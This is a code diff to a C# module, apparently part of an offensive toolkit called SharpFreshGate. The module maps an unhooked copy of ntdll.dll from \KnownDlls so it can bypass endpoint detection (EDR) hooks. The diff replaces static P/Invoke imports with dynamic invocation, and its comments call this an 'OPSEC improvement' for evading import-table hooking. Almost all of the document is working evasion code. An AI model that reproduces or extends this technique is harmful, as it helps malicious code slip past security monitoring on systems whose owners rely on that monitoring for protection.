@@ -3,6 +3,9 @@
  * 
  * Loads a clean, unhooked copy of ntdll.dll from \KnownDlls\ section object
  * to bypass EDR hooks on the process's loaded ntdll.
+ * 
+ * OPSEC Improvement: Uses dynamic invocation instead of static P/Invoke
+ * to avoid IAT hooking before clean ntdll is loaded.
  */
 
 using System;
@@ -15,33 +18,6 @@ namespace SharpFreshGate.Core
     /// </summary>
     public static class FreshNtdll
     {
-        [DllImport("ntdll.dll")]
-        private static extern int NtOpenSection(
-            out IntPtr SectionHandle,
-            uint DesiredAccess,
-            ref OBJECT_ATTRIBUTES ObjectAttributes);
-
-        [DllImport("ntdll.dll")]
-        private static extern int NtMapViewOfSection(
-            IntPtr SectionHandle,
-            IntPtr ProcessHandle,
-            ref IntPtr BaseAddress,
-            IntPtr ZeroBits,
-            IntPtr CommitSize,
-            IntPtr SectionOffset,
-            ref uint ViewSize,
-            uint InheritDisposition,
-            uint AllocationType,
-            uint Win32Protect);
-
-        [DllImport("ntdll.dll")]
-        private static extern int NtClose(IntPtr Handle);
-
-        [DllImport("ntdll.dll")]
-        private static extern void RtlInitUnicodeString(
-            ref UNICODE_STRING DestinationString,
-            [MarshalAs(UnmanagedType.LPWStr)] string SourceString);
-
         private static IntPtr _cleanNtdllBase = IntPtr.Zero;
         private static IntPtr _sectionHandle = IntPtr.Zero;
 
@@ -61,6 +37,7 @@ namespace SharpFreshGate.Core
 
         /// <summary>
         /// Load clean ntdll from \KnownDlls\ntdll.dll section object
+        /// OPSEC: Uses dynamic invocation instead of static P/Invoke
         /// </summary>
         private static bool LoadCleanNtdll()
         {
@@ -70,7 +47,7 @@ namespace SharpFreshGate.Core
             {
                 // Initialize UNICODE_STRING for "\KnownDlls\ntdll.dll"
                 UNICODE_STRING objectName = new UNICODE_STRING();
-                RtlInitUnicodeString(ref objectName, @"\KnownDlls\ntdll.dll");
+                DynamicInvoke.RtlInitUnicodeString(ref objectName, @"\KnownDlls\ntdll.dll");
 
                 // Initialize OBJECT_ATTRIBUTES
                 OBJECT_ATTRIBUTES objAttr = new OBJECT_ATTRIBUTES
@@ -87,10 +64,10 @@ namespace SharpFreshGate.Core
 
                 try
                 {
-                    // Open the section object
+                    // Open the section object (via dynamic invocation)
                     // SECTION_MAP_READ = 0x0004
                     const uint SECTION_MAP_READ = 0x0004;
-                    int status = NtOpenSection(out _sectionHandle, SECTION_MAP_READ, ref objAttr);
+                    int status = DynamicInvoke.NtOpenSection(out _sectionHandle, SECTION_MAP_READ, ref objAttr);
 
                     // NT_SUCCESS: Accept both 0x0xxxxxxx (success) and 0x4xxxxxxx (informational) status codes
                     if (status < 0)
@@ -101,12 +78,12 @@ namespace SharpFreshGate.Core
 
                     Logger.Info($"Opened \\KnownDlls\\ntdll.dll section. Handle: 0x{_sectionHandle.ToString("X")}");
 
-                    // Map the section into our process
+                    // Map the section into our process (via dynamic invocation)
                     IntPtr baseAddress = IntPtr.Zero;
                     uint viewSize = 0;
 
                     // ViewShare = 2, PAGE_READONLY = 0x02
-                    status = NtMapViewOfSection(
+                    status = DynamicInvoke.NtMapViewOfSection(
                         _sectionHandle,
                         new IntPtr(-1), // Current process
                         ref baseAddress,
@@ -123,7 +100,7 @@ namespace SharpFreshGate.Core
                     if (status < 0)
                     {
                         Logger.Error($"NtMapViewOfSection failed. NTSTATUS: 0x{status:X8}");
-                        NtClose(_sectionHandle);
+                        DynamicInvoke.NtClose(_sectionHandle);
                         return false;
                     }
 
@@ -150,30 +127,11 @@ namespace SharpFreshGate.Core
         {
             if (_sectionHandle != IntPtr.Zero)
             {
-                NtClose(_sectionHandle);
+                DynamicInvoke.NtClose(_sectionHandle);
                 _sectionHandle = IntPtr.Zero;
             }
             // Note: We don't unmap the view as it may still be in use
             // The OS will clean it up when the process exits
         }
-    }
-
-    [StructLayout(LayoutKind.Sequential)]
-    internal struct UNICODE_STRING
-    {
-        public ushort Length;
-        public ushort MaximumLength;
-        public IntPtr Buffer;
-    }
-
-    [StructLayout(LayoutKind.Sequential)]
-    internal struct OBJECT_ATTRIBUTES
-    {
-        public int Length;
-        public IntPtr RootDirectory;
-        public IntPtr ObjectName;
-        public uint Attributes;
-        public IntPtr SecurityDescriptor;
-        public IntPtr SecurityQualityOfService;
     }
 }
